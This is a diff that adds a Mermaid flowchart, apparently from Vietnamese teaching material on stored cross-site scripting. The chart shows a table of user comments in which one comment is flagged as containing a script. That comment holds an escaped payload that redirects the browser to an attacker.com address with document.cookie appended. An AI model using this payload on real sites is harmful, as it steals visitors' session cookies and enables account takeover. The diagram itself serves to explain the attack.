@@ -1,0 +1,6 @@
+flowchart LR
+  tbl["<b>COMMENT</b><br/>────────────────────<br/>Hello everyone!<br/>Great product<br/>...<br/>Nice chat everyone! #lt;script#gt;window.location=#quot;http://attacker<br/>.com/?cookie=#quot;+document.cookie#lt;/script#gt;"]
+  n["← bình luận thứ N<br/>CHỨA SCRIPT"] --> tbl
+  classDef bad fill:#fdecea,stroke:#d9534f,color:#222
+  class n bad
+  style tbl text-align:left
